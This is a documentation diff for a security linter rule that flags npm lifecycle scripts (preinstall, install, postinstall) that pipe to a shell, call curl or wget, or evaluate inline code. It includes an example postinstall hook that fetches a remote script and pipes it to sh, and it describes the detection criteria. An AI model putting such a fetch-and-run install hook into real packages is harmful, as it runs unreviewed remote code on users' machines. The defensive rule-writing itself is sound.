@@ -638,6 +638,29 @@ with a documented reason.
 API_KEY=synthetic-secret-123
 ```
 
+## supply-chain/lifecycle-script
+
+Severity: `error` | CWE: CWE-829 | OWASP: A08:2021-Software and Data Integrity Failures | Applies to: `**/package.json`
+
+Flags `preinstall`, `install` and `postinstall` scripts whose command uses a
+shell pipeline, invokes `curl` or `wget`, runs inline JavaScript with
+`node -e` or `node --eval`, or executes a script or URL outside the
+repository. Findings point at the script value.
+
+```json
+{
+  "scripts": {
+    "postinstall": "curl -fsSL https://example.com/install.sh | sh"
+  }
+}
+```
+
+A local build script inside the repository (for example,
+`"postinstall": "node ./scripts/build.js"`) is allowed by this scoped rule.
+
+Remove unnecessary lifecycle scripts or replace remote fetches and inline
+evaluation with a reviewed script checked into the repository.
+
 ## Adding a rule
 
 See [CONTRIBUTING.md](../CONTRIBUTING.md) for the contract and
